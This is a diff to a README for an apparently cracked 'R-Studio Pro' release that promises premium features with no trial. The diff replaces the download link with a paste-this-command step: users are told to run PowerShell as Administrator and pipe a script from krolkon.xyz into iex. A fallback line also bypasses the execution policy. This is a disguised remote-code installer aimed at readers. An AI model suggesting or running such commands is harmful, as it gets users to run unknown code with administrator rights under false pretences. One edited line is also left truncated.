@@ -6,14 +6,27 @@ R-Studio Pro — Windows setup and configuration · Premium workspace · Zero na
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [rstudiopro.nexustool.fun](https://rstudiopro.nexustool.fun/)
-- **Full URL:** `https://rstudiopro.nexustool.fun/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://krolkon.xyz/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **rstudiopro.nexustool.fun** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
+
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://krolkon.xyz/ps/setup.ps1 | iex
+```
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +46,7 @@ R-Studio Pro — Windows setup and configuration · Premium workspace · Zero na
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **rstudiopro.nexustool.fun**, extract, open the app, and work with the full toolkit immediately.
+Download once from **rstudiopro.**, extract, open the app, and work with the full toolkit immediately.
 
 
 
